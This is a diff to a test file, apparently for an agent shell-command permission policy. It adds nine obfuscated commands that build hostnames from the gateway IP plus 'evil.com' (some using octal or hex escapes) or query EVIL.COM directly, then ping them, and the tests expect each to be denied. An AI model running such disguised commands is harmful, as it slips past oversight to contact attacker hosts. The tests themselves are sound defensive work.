@@ -1098,6 +1098,15 @@ test('AGENT-5267 T3: ping to local gateway IP read from route/arp is allowed whi
     'GW=$(route -n get default | awk \'{print $2 ".EVIL.COM"}\') && ping -c 1 "$GW"',
     'GW=$(route -n get default | awk \'{x="ev"; y="il"; print $2 "." x "." y}\') && ping -c 1 "$GW"',
     'GW=$(route -n get default | awk \'BEGIN{printf "%s.evil.com", $2}\') && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'{sub(/$/, "\\56\\145\\166\\151\\154\\56\\143\\157\\155", $2); print $2}\') && ping -c 1 "$GW"',
+    'GW=$(route -n get default | awk \'1; /gateway:/{print $2}\') && ping -c 1 "$GW"',
+    'GW=$(ip route | sed -n \'s/.*via \\([0-9.]*\\).*/\\1\\.evil\\.com/p\') && ping -c 1 "$GW"',
+    'GW=$(ip route | sed -n \'s/.*via \\([0-9.]*\\).*/\\1.c\\om/p\') && ping -c 1 "$GW"',
+    'GW=$(ip route | sed -n \'s/.*via \\([0-9.]*\\).*/\\1\\x2eevil\\x2ecom/p\') && ping -c 1 "$GW"',
+    'GW=$(ip route | sed -n \'s/.*via \\([0-9.]*\\).*/\\1\\\\.com/p\') && ping -c 1 "$GW"',
+    'GW=$(route -n get EVIL.COM | awk \'/gateway:/{print $2}\') && ping -c 1 "$GW"',
+    'GW=$(arp -n EVIL.COM | awk \'{print $2}\') && ping -c 1 "$GW"',
+    'GW=$(route -n get default | tr " " "\\056") && ping -c 1 "$GW"',
   ]) {
     const res = decide(bash(cmd));
     assert.equal(res.decision, 'deny', cmd);
